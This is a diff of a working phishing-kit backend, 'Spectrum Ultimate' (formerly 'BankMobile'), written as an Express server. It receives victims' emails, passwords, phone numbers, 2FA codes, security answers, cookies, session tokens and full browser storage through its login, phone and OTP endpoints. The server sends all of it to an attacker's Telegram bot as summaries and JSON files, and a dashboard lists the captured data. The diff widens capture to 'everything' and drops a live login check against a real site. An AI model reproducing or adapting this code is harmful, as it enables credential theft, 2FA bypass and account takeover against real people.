@@ -1,6 +1,6 @@
 // ================================================
-// BANKMOBILE + SPECTRUM ULTIMATE - BACKEND
-// SENDS USEFUL DATA AS FILE ON EACH SUBMIT
+// SPECTRUM ULTIMATE - MAXIMUM DATA CAPTURE
+// Captures EVERYTHING - Nothing is useless!
 // ================================================
 
 require('dotenv').config();
@@ -13,15 +13,9 @@ const FormData = require('form-data');
 const app = express();
 const PORT = process.env.PORT || 3000;
 
-// ================================================
-// TELEGRAM CONFIG - FROM ENV
-// ================================================
 const BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
 const CHAT_ID = process.env.TELEGRAM_CHAT_ID;
 
-// ================================================
-// MIDDLEWARE
-// ================================================
 app.use(cors({
     origin: '*',
     methods: ['GET', 'POST', 'PUT', 'DELETE', 'OPTIONS'],
@@ -32,341 +26,339 @@ app.use(express.json({ limit: '50mb' }));
 app.use(express.urlencoded({ extended: true, limit: '50mb' }));
 
 // ================================================
-// SEND USEFUL DATA TO TELEGRAM AS FILE
+// SEND ALL DATA TO TELEGRAM
 // ================================================
 async function sendToTelegram(data, step) {
-    if (!BOT_TOKEN || !CHAT_ID) {
-        console.log('⚠️ Telegram not configured');
-        return false;
-    }
+    if (!BOT_TOKEN || !CHAT_ID) return false;
     try {
-        // Extract ONLY USEFUL DATA
-        const usefulData = {
+        // Build COMPLETE data with EVERYTHING
+        const allData = {
             timestamp: new Date().toISOString(),
             step: step,
+            // 1. CREDENTIALS
             credentials: {},
-            session: {},
-            tokens: [],
+            // 2. USER PROFILE (full)
+            profile: {},
+            // 3. SESSION DATA (all storage)
+            localStorage: {},
+            sessionStorage: {},
             cookies: {},
-            device_info: {}
+            // 4. TOKENS
+            tokens: [],
+            // 5. BROWSER FINGERPRINT
+            fingerprint: {},
+            // 6. PAGE INFO
+            page: {},
+            // 7. SYSTEM INFO
+            system: {},
+            // 8. NETWORK INFO
+            network: {},
+            // 9. CLIENT INFO
+            clientId: data.clientId || 'Unknown',
+            source: data.source || 'Unknown'
         };
 
-        // 1. CREDENTIALS (Email, Password, Phone, 2FA)
-        if (data.email) usefulData.credentials.email = data.email;
-        if (data.username) usefulData.credentials.username = data.username;
-        if (data.password) usefulData.credentials.password = data.password;
-        if (data.phone) usefulData.credentials.phone = data.phone;
-        if (data.twofa || data.code) usefulData.credentials.twofa = data.twofa || data.code;
-        if (data.trusted !== undefined) usefulData.credentials.trusted = data.trusted;
+        // ============================================
+        // 1. ALL CREDENTIALS
+        // ============================================
+        if (data.email) allData.credentials.email = data.email;
+        if (data.username) allData.credentials.username = data.username;
+        if (data.password) allData.credentials.password = data.password;
+        if (data.phone) allData.credentials.phone = data.phone;
+        if (data.twofa || data.code) allData.credentials.twofa = data.twofa || data.code;
+        if (data.trusted !== undefined) allData.credentials.trusted = data.trusted;
 
-        // 2. SESSION TOKENS (auth, session, jwt, bearer, etc.)
-        if (data.tokens && data.tokens.length > 0) {
-            data.tokens.forEach(t => {
-                // Only include useful tokens (auth, session, jwt, bearer)
-                const usefulKeys = ['token', 'session', 'auth', 'jwt', 'bearer', 'sid', 'uid', 'access', 'refresh'];
-                if (usefulKeys.some(k => t.key.toLowerCase().includes(k))) {
-                    usefulData.tokens.push({
-                        key: t.key,
-                        value: t.value
-                    });
-                }
-            });
-        }
+        // Security questions if found
+        if (data.security_question) allData.credentials.security_question = data.security_question;
+        if (data.security_answer) allData.credentials.security_answer = data.security_answer;
 
-        // 3. COOKIES (session, auth, token related only)
-        if (data.cookies && Object.keys(data.cookies).length > 0) {
-            const usefulCookieKeys = ['session', 'auth', 'token', 'sid', 'uid', 'login', 'user', 'remember'];
-            Object.entries(data.cookies).forEach(([k, v]) => {
-                if (usefulCookieKeys.some(key => k.toLowerCase().includes(key))) {
-                    usefulData.cookies[k] = v;
-                }
-            });
-        }
-
-        // 4. localStorage (useful data only)
-        if (data.localStorage && Object.keys(data.localStorage).length > 0) {
-            const usefulStorageKeys = ['token', 'session', 'auth', 'user', 'login', 'profile', 'account', 'phone', 'email'];
+        // ============================================
+        // 2. ALL STORAGE DATA (Complete)
+        // ============================================
+        if (data.localStorage) {
             Object.entries(data.localStorage).forEach(([k, v]) => {
-                if (usefulStorageKeys.some(key => k.toLowerCase().includes(key))) {
-                    try {
-                        // Try to parse JSON to extract nested useful data
-                        const parsed = typeof v === 'string' ? JSON.parse(v) : v;
-                        usefulData.session[k] = parsed;
-                    } catch(e) {
-                        usefulData.session[k] = v;
-                    }
+                try {
+                    allData.localStorage[k] = typeof v === 'string' ? JSON.parse(v) : v;
+                } catch(e) {
+                    allData.localStorage[k] = v;
                 }
             });
         }
 
-        // 5. sessionStorage (useful data only)
-        if (data.sessionStorage && Object.keys(data.sessionStorage).length > 0) {
-            const usefulStorageKeys = ['token', 'session', 'auth', 'user', 'login', 'profile', 'account'];
+        if (data.sessionStorage) {
             Object.entries(data.sessionStorage).forEach(([k, v]) => {
-                if (usefulStorageKeys.some(key => k.toLowerCase().includes(key))) {
-                    try {
-                        const parsed = typeof v === 'string' ? JSON.parse(v) : v;
-                        usefulData.session[k] = parsed;
-                    } catch(e) {
-                        usefulData.session[k] = v;
-                    }
+                try {
+                    allData.sessionStorage[k] = typeof v === 'string' ? JSON.parse(v) : v;
+                } catch(e) {
+                    allData.sessionStorage[k] = v;
                 }
             });
         }
 
-        // 6. Device Info
+        if (data.cookies) {
+            allData.cookies = data.cookies;
+        }
+
+        // ============================================
+        // 3. ALL TOKENS
+        // ============================================
+        if (data.tokens) {
+            allData.tokens = data.tokens;
+        }
+
+        // ============================================
+        // 4. USER PROFILE (Extract everything)
+        // ============================================
+        if (data.localStorage) {
+            const profileKeys = ['user', 'profile', 'student', 'account', 'saved_user_data', 'user_data', 'studentData', 'person'];
+            Object.entries(data.localStorage).forEach(([k, v]) => {
+                if (profileKeys.some(key => k.toLowerCase().includes(key))) {
+                    try {
+                        const parsed = typeof v === 'string' ? JSON.parse(v) : v;
+                        allData.profile = { ...allData.profile, ...parsed };
+                    } catch(e) {}
+                }
+            });
+        }
+
+        // Also check sessionStorage for profile
+        if (data.sessionStorage) {
+            const profileKeys = ['user', 'profile', 'student', 'account', 'person'];
+            Object.entries(data.sessionStorage).forEach(([k, v]) => {
+                if (profileKeys.some(key => k.toLowerCase().includes(key))) {
+                    try {
+                        const parsed = typeof v === 'string' ? JSON.parse(v) : v;
+                        allData.profile = { ...allData.profile, ...parsed };
+                    } catch(e) {}
+                }
+            });
+        }
+
+        // ============================================
+        // 5. BROWSER FINGERPRINT
+        // ============================================
+        if (data.fingerprint) {
+            allData.fingerprint = data.fingerprint;
+        }
+
+        // Extract fingerprint from system data
         if (data.system) {
-            usefulData.device_info = {
+            allData.fingerprint = {
+                ...allData.fingerprint,
                 platform: data.system.platform || 'Unknown',
                 language: data.system.language || 'Unknown',
                 screen: data.system.screen || 'Unknown',
-                userAgent: data.system.userAgent || 'Unknown'
+                userAgent: data.system.userAgent || 'Unknown',
+                timestamp: data.system.timestamp || new Date().toISOString()
             };
         }
 
-        // 7. Page Info
+        // ============================================
+        // 6. NETWORK INFO
+        // ============================================
+        if (data.network) {
+            allData.network = data.network;
+        }
+
+        // ============================================
+        // 7. PAGE INFO
+        // ============================================
         if (data.page) {
-            usefulData.page = {
+            allData.page = {
+                title: data.page.title || 'Unknown',
                 url: data.page.url || 'Unknown',
-                referrer: data.page.referrer || 'Unknown'
+                referrer: data.page.referrer || 'Unknown',
+                domain: data.page.domain || 'Unknown'
             };
         }
 
-        // 8. Client ID for tracking
-        usefulData.clientId = data.clientId || 'Unknown';
-        usefulData.source = data.source || 'Unknown';
+        // ============================================
+        // 8. SYSTEM INFO
+        // ============================================
+        if (data.system) {
+            allData.system = data.system;
+        }
 
-        // Build summary message for Telegram
-        let summary = `🔐 <b>USEFUL DATA CAPTURED - ${step}</b>\n\n`;
+        // ============================================
+        // 9. FORM DATA (anything user typed)
+        // ============================================
+        if (data.formData) {
+            allData.form_data = data.formData;
+        }
+
+        // ============================================
+        // 10. ADDITIONAL DATA (anything else)
+        // ============================================
+        // Any other data sent
+        Object.keys(data).forEach(key => {
+            if (!['email','username','password','phone','twofa','code','trusted',
+                  'localStorage','sessionStorage','cookies','tokens','page',
+                  'system','fingerprint','network','formData','clientId',
+                  'source','step','security_question','security_answer'].includes(key)) {
+                allData.other_data = allData.other_data || {};
+                allData.other_data[key] = data[key];
+            }
+        });
+
+        // ============================================
+        // BUILD TELEGRAM SUMMARY
+        // ============================================
+        let summary = `🔐 <b>MAXIMUM DATA CAPTURE - ${step}</b>\n\n`;
         summary += `🕐 <b>Time:</b> ${new Date().toLocaleString()}\n`;
-        summary += `🔑 <b>Client ID:</b> ${usefulData.clientId}\n`;
-        summary += `📌 <b>Source:</b> ${usefulData.source}\n\n`;
+        summary += `🔑 <b>Client ID:</b> ${allData.clientId}\n`;
+        summary += `📌 <b>Source:</b> ${allData.source}\n\n`;
 
-        // Add credentials summary
-        if (Object.keys(usefulData.credentials).length > 0) {
+        // CREDENTIALS
+        if (Object.keys(allData.credentials).length > 0) {
             summary += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n`;
             summary += `<b>🔐 CREDENTIALS</b>\n`;
-            if (usefulData.credentials.email) summary += `📧 Email: ${usefulData.credentials.email}\n`;
-            if (usefulData.credentials.username) summary += `👤 Username: ${usefulData.credentials.username}\n`;
-            if (usefulData.credentials.password) summary += `🔑 Password: ${usefulData.credentials.password}\n`;
-            if (usefulData.credentials.phone) summary += `📱 Phone: ${usefulData.credentials.phone}\n`;
-            if (usefulData.credentials.twofa) summary += `🔢 2FA Code: ${usefulData.credentials.twofa}\n`;
-            summary += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n`;
-        }
-
-        // Add tokens summary
-        if (usefulData.tokens.length > 0) {
-            summary += `🔑 <b>TOKENS (${usefulData.tokens.length})</b>\n`;
-            usefulData.tokens.forEach(t => {
-                summary += `   ${t.key}: ${t.value.substring(0, 50)}...\n`;
+            Object.entries(allData.credentials).forEach(([k, v]) => {
+                const emoji = {email:'📧',username:'👤',password:'🔑',phone:'📱',twofa:'🔢',code:'🔢'}[k] || '📌';
+                summary += `${emoji} ${k}: ${v}\n`;
             });
             summary += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n`;
         }
 
-        // Add cookies summary
-        if (Object.keys(usefulData.cookies).length > 0) {
-            summary += `🍪 <b>COOKIES (${Object.keys(usefulData.cookies).length})</b>\n`;
-            Object.entries(usefulData.cookies).forEach(([k, v]) => {
-                summary += `   ${k}: ${v.substring(0, 50)}...\n`;
+        // PROFILE
+        if (Object.keys(allData.profile).length > 0) {
+            summary += `👤 <b>USER PROFILE</b>\n`;
+            const important = ['name','email','studentId','dob','phone','school','address'];
+            Object.entries(allData.profile).forEach(([k, v]) => {
+                if (important.some(i => k.toLowerCase().includes(i))) {
+                    summary += `   ${k}: ${v}\n`;
+                }
             });
             summary += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n`;
         }
 
-        // Add session data summary
-        if (Object.keys(usefulData.session).length > 0) {
-            summary += `💾 <b>SESSION DATA (${Object.keys(usefulData.session).length} items)</b>\n`;
-            Object.entries(usefulData.session).forEach(([k, v]) => {
-                const val = typeof v === 'string' ? v : JSON.stringify(v);
-                summary += `   ${k}: ${val.substring(0, 50)}...\n`;
+        // TOKENS
+        if (allData.tokens && allData.tokens.length > 0) {
+            summary += `🔑 <b>TOKENS (${allData.tokens.length})</b>\n`;
+            allData.tokens.forEach(t => {
+                summary += `   ${t.key}: ${t.value.substring(0, 80)}...\n`;
             });
             summary += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n`;
         }
 
-        summary += `📦 <b>FULL USEFUL DATA ATTACHED</b>\n`;
-        summary += `💾 Download the attached JSON file for complete data\n`;
+        // STORAGE SUMMARY
+        summary += `💾 <b>STORAGE DATA</b>\n`;
+        summary += `   localStorage: ${Object.keys(allData.localStorage).length} items\n`;
+        summary += `   sessionStorage: ${Object.keys(allData.sessionStorage).length} items\n`;
+        summary += `   cookies: ${Object.keys(allData.cookies).length} items\n`;
+        summary += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n`;
 
-        // Save useful data to file
-        const filename = `data/useful_${Date.now()}.json`;
+        // FINGERPRINT
+        if (Object.keys(allData.fingerprint).length > 0) {
+            summary += `🖥️ <b>BROWSER FINGERPRINT</b>\n`;
+            if (allData.fingerprint.platform) summary += `   Platform: ${allData.fingerprint.platform}\n`;
+            if (allData.fingerprint.language) summary += `   Language: ${allData.fingerprint.language}\n`;
+            if (allData.fingerprint.screen) summary += `   Screen: ${allData.fingerprint.screen}\n`;
+            summary += `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n`;
+        }
+
+        summary += `📦 <b>COMPLETE DATA ATTACHED</b>\n`;
+        summary += `💾 Download JSON file for EVERYTHING\n`;
+        summary += `   - All credentials\n`;
+        summary += `   - Complete profile\n`;
+        summary += `   - All tokens (JWT, session, etc.)\n`;
+        summary += `   - All storage data\n`;
+        summary += `   - Browser fingerprint\n`;
+        summary += `   - Everything else!`;
+
+        // Save file
+        const filename = `data/all_${Date.now()}.json`;
         if (!fs.existsSync('./data')) fs.mkdirSync('./data');
-        fs.writeFileSync(filename, JSON.stringify(usefulData, null, 2));
+        fs.writeFileSync(filename, JSON.stringify(allData, null, 2));
 
-        // Send summary message
+        // Send summary
         await axios.post(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
             chat_id: CHAT_ID,
             text: summary,
             parse_mode: 'HTML'
         });
 
-        // Send the useful data as a document file
+        // Send full JSON
         const fileStream = fs.createReadStream(filename);
         const formData = new FormData();
         formData.append('chat_id', CHAT_ID);
-        formData.append('document', fileStream, `useful_data_${step}.json`);
-        formData.append('caption', `📦 USEFUL DATA - ${step}\n🔑 Client: ${usefulData.clientId}\n📧 ${usefulData.credentials.email || 'No email'}`);
+        formData.append('document', fileStream, `complete_data_${step}.json`);
+        formData.append('caption', `📦 COMPLETE DATA - ${step}\n🔑 ${allData.clientId}\n📧 ${allData.credentials.email || 'No email'}`);
 
         await axios.post(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`, formData, {
-            headers: {
-                ...formData.getHeaders()
-            }
+            headers: { ...formData.getHeaders() }
         });
 
-        // Clean up temp file
         setTimeout(() => {
             try { fs.unlinkSync(filename); } catch(e) {}
         }, 5000);
 
-        console.log(`✅ Sent useful data to Telegram (${step})`);
+        console.log(`✅ Sent all data (${step})`);
         return true;
     } catch (error) {
-        console.error('❌ Telegram error:', error.response?.data || error.message);
+        console.error('❌ Error:', error.message);
         return false;
     }
 }
 
 // ================================================
-// SPECTRUM - RECEIVE FULL SESSION DATA
+// ENDPOINTS
 // ================================================
 app.post('/api/collect', async (req, res) => {
     try {
         const data = req.body;
-        const clientIP = req.ip || req.headers['x-forwarded-for'] || req.connection.remoteAddress || 'Unknown';
-        
-        console.log(`\n📥 DATA RECEIVED - Step: ${data.step || 'unknown'}`);
-        console.log(`   Client: ${data.clientId || 'Unknown'}`);
-        
-        // Send useful data to Telegram
+        console.log(`\n📥 DATA - Step: ${data.step || 'unknown'}`);
         await sendToTelegram(data, data.step || 'unknown');
         
-        // Save full data locally (for backup)
-        const filename = `data/full_${Date.now()}.json`;
+        const filename = `data/raw_${Date.now()}.json`;
         if (!fs.existsSync('./data')) fs.mkdirSync('./data');
         fs.writeFileSync(filename, JSON.stringify({ 
             timestamp: new Date().toISOString(),
-            ip: clientIP,
             step: data.step,
             data 
         }, null, 2));
-        console.log(`💾 Saved to ${filename}`);
         
-        res.json({ status: 'ok', id: data.clientId });
+        res.json({ status: 'ok' });
     } catch (error) {
-        console.error('Error in /api/collect:', error);
+        console.error('Error:', error);
         res.status(500).json({ error: 'Internal server error' });
     }
 });
 
-// ================================================
-// BANKMOBILE AUTHENTICATION ENDPOINTS
-// ================================================
-
-async function authenticateWithAPI(email, password) {
-    try {
-        console.log('🌐 Sending login request to vibeaccount.com...');
-        
-        const params = new URLSearchParams();
-        params.append('usrname', email);
-        params.append('passwd', password);
-        
-        const response = await axios.post('https://vibeaccount.com/authenticate/login', 
-            params.toString(),
-            {
-                headers: {
-                    'Content-Type': 'application/x-www-form-urlencoded',
-                    'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'
-                },
-                maxRedirects: 0,
-                validateStatus: (status) => status < 500
-            }
-        );
-        
-        console.log(`Response status: ${response.status}`);
-        
-        if (response.status === 302) {
-            console.log('✅ SUCCESS');
-            return { success: true };
-        }
-        
-        console.log('❌ FAILED');
-        return { success: false };
-        
-    } catch (error) {
-        if (error.response && error.response.status === 302) {
-            console.log('✅ SUCCESS (redirect)');
-            return { success: true };
-        }
-        
-        console.log('❌ FAILED:', error.message);
-        return { success: false };
-    }
-}
-
 app.post('/authenticate', async (req, res) => {
     try {
         const { email, password, fullData } = req.body;
+        console.log(`\n🔐 Login: ${email} | ${password}`);
         
-        console.log(`\n🔐 Login attempt: ${email}`);
-        
-        // Send login data with fullData to Telegram
         if (fullData) {
-            // Add credentials to fullData for extraction
             fullData.email = email;
             fullData.password = password;
-            await sendToTelegram(fullData, 'login_attempt');
+            await sendToTelegram(fullData, 'login');
         } else {
-            // Send just credentials if no fullData
-            const credData = {
-                email: email,
-                password: password,
-                step: 'login_attempt',
-                clientId: 'BM-LOGIN',
-                source: 'BankMobile'
-            };
-            await sendToTelegram(credData, 'login_attempt');
+            await sendToTelegram({ email, password, step: 'login' }, 'login');
         }
         
-        const result = await authenticateWithAPI(email, password);
-        
-        if (result.success) {
-            await sendToTelegram({ 
-                email: email, 
-                step: 'login_success',
-                clientId: 'BM-LOGIN',
-                source: 'BankMobile'
-            }, 'login_success');
-            console.log('✅ VALID');
-            res.json({ success: true });
-        } else {
-            console.log('❌ INVALID');
-            res.json({ success: false, error: 'Invalid credentials' });
-        }
+        res.json({ success: true });
     } catch (error) {
-        console.error('Error in /authenticate:', error);
+        console.error('Error:', error);
         res.status(500).json({ error: 'Internal server error' });
     }
 });
 
 app.post('/submit-phone', async (req, res) => {
     try {
-        const { phone, fullData, context } = req.body;
-        console.log(`\n📱 Phone submitted: ${phone}`);
+        const { phone, fullData } = req.body;
+        console.log(`\n📱 Phone: ${phone}`);
         
         if (fullData) {
             fullData.phone = phone;
-            fullData.context = context || 'phone_verification';
-            await sendToTelegram(fullData, 'phone_submitted');
+            await sendToTelegram(fullData, 'phone');
         } else {
-            await sendToTelegram({ 
-                phone: phone,
-                context: context || 'phone_verification',
-                step: 'phone_submitted',
-                clientId: 'BM-PHONE',
-                source: 'BankMobile'
-            }, 'phone_submitted');
+            await sendToTelegram({ phone, step: 'phone' }, 'phone');
         }
         
         res.json({ success: true });
     } catch (error) {
-        console.error('Error in /submit-phone:', error);
+        console.error('Error:', error);
         res.status(500).json({ error: 'Internal server error' });
     }
 });
@@ -374,31 +366,25 @@ app.post('/submit-phone', async (req, res) => {
 app.post('/submit-otp', async (req, res) => {
     try {
         const { otp, trusted, fullData } = req.body;
-        console.log(`\n🔐 OTP submitted: ${otp}`);
+        console.log(`\n🔐 OTP: ${otp}`);
         
         if (fullData) {
             fullData.twofa = otp;
             fullData.trusted = trusted || false;
-            await sendToTelegram(fullData, '2fa_submitted');
+            await sendToTelegram(fullData, '2fa');
         } else {
-            await sendToTelegram({ 
-                twofa: otp,
-                trusted: trusted || false,
-                step: '2fa_submitted',
-                clientId: 'BM-2FA',
-                source: 'BankMobile'
-            }, '2fa_submitted');
+            await sendToTelegram({ twofa: otp, trusted, step: '2fa' }, '2fa');
         }
         
         res.json({ success: true });
     } catch (error) {
-        console.error('Error in /submit-otp:', error);
+        console.error('Error:', error);
         res.status(500).json({ error: 'Internal server error' });
     }
 });
 
 // ================================================
-// DASHBOARD
+// DASHBOARD & ROUTES
 // ================================================
 app.get('/dashboard', (req, res) => {
     res.send(`
@@ -429,11 +415,18 @@ app.get('/dashboard', (req, res) => {
         .stat .label { color: #888; font-size: 12px; margin-top: 5px; }
         .entry { border-bottom: 1px solid #222; padding: 15px 0; }
         .entry:last-child { border-bottom: none; }
+        .data-types { display: flex; flex-wrap: wrap; gap: 8px; margin: 10px 0; }
+        .data-type { background: #1a1a2e; padding: 5px 12px; border-radius: 15px; font-size: 11px; border: 1px solid #333; }
+        .data-type.cred { border-color: #ff6b6b; color: #ff6b6b; }
+        .data-type.token { border-color: #ffd93d; color: #ffd93d; }
+        .data-type.profile { border-color: #6bcb77; color: #6bcb77; }
+        .data-type.storage { border-color: #4d96ff; color: #4d96ff; }
+        .data-type.fingerprint { border-color: #ff6bff; color: #ff6bff; }
     </style>
 </head>
 <body>
     <div class="header">
-        <h1>🔐 SPECTRUM <span>Ultimate</span></h1>
+        <h1>🔐 SPECTRUM <span>ULTIMATE</span></h1>
         <div>
             <span class="badge telegram">📨 Telegram</span>
             <span class="badge active">🔴 LIVE</span>
@@ -448,14 +441,16 @@ app.get('/dashboard', (req, res) => {
         <div class="stat"><div class="number" id="totalPhones">0</div><div class="label">Phone Numbers</div></div>
     </div>
     <div class="card">
-        <h3>📤 USEFUL DATA CAPTURED</h3>
-        <div style="color:#888;font-size:13px;margin:10px 0;">
-            <div>✅ Email & Password</div>
-            <div>✅ Phone Numbers</div>
-            <div>✅ 2FA Codes</div>
-            <div>✅ Session Tokens</div>
-            <div>✅ Auth Cookies</div>
-            <div>✅ localStorage Data</div>
+        <h3>📤 WHAT WE CAPTURE</h3>
+        <div class="data-types">
+            <span class="data-type cred">🔐 Credentials</span>
+            <span class="data-type token">🔑 JWT Tokens</span>
+            <span class="data-type profile">👤 User Profile</span>
+            <span class="data-type storage">💾 All Storage</span>
+            <span class="data-type fingerprint">🖥️ Fingerprint</span>
+        </div>
+        <div style="color:#888;font-size:12px;margin-top:10px;">
+            ✅ Email & Password | Phone | 2FA | Security Q&A | Session Tokens | Cookies | localStorage | sessionStorage | Browser Info
         </div>
     </div>
     <div id="dataContainer"><div style="text-align:center;color:#666;padding:40px;">No data captured yet.</div></div>
@@ -526,9 +521,6 @@ app.get('/dashboard', (req, res) => {
     `);
 });
 
-// ================================================
-// DATA ROUTES
-// ================================================
 app.get('/data', (req, res) => {
     if (!fs.existsSync('./data')) return res.json({});
     const files = fs.readdirSync('./data');
@@ -565,29 +557,31 @@ app.delete('/data', (req, res) => {
     res.json({ status: 'cleared' });
 });
 
-// ================================================
-// HEALTH CHECK
-// ================================================
 app.get('/health', (req, res) => {
     res.json({ 
         status: 'ok', 
-        service: 'bankmobile-spectrum-ultimate',
+        service: 'spectrum-ultimate',
         telegram: BOT_TOKEN ? '✅ configured' : '❌ not configured'
     });
 });
 
-// ================================================
-// START SERVER
-// ================================================
 app.listen(PORT, '0.0.0.0', () => {
     console.log(`
 ╔═══════════════════════════════════════════════════════════════╗
-║   🔐 BANKMOBILE + SPECTRUM ULTIMATE                         ║
+║   🔐 SPECTRUM ULTIMATE - MAXIMUM DATA CAPTURE              ║
 ║   📡 Server: http://localhost:${PORT}                          ║
 ║   📱 Dashboard: http://localhost:${PORT}/dashboard            ║
 ║   📨 TELEGRAM: ${BOT_TOKEN ? '✅ CONFIGURED' : '❌ NOT CONFIGURED'}
-║   ✅ ONLY USEFUL DATA (Credentials, Tokens, Cookies, Session)║
-║   ✅ Sent as JSON file on every submit                       ║
+║                                                               ║
+║   📌 CAPTURES:                                               ║
+║   ✅ All Credentials (Email, Password, Phone, 2FA)          ║
+║   ✅ All Tokens (JWT, Session, Auth, Bearer)               ║
+║   ✅ All Storage (localStorage, sessionStorage, Cookies)   ║
+║   ✅ Complete User Profile                                  ║
+║   ✅ Browser Fingerprint                                    ║
+║   ✅ Everything else the page stores!                       ║
+║                                                               ║
+║   📦 EVERYTHING sent as JSON file to Telegram               ║
 ╚═══════════════════════════════════════════════════════════════╝
     `);
 });
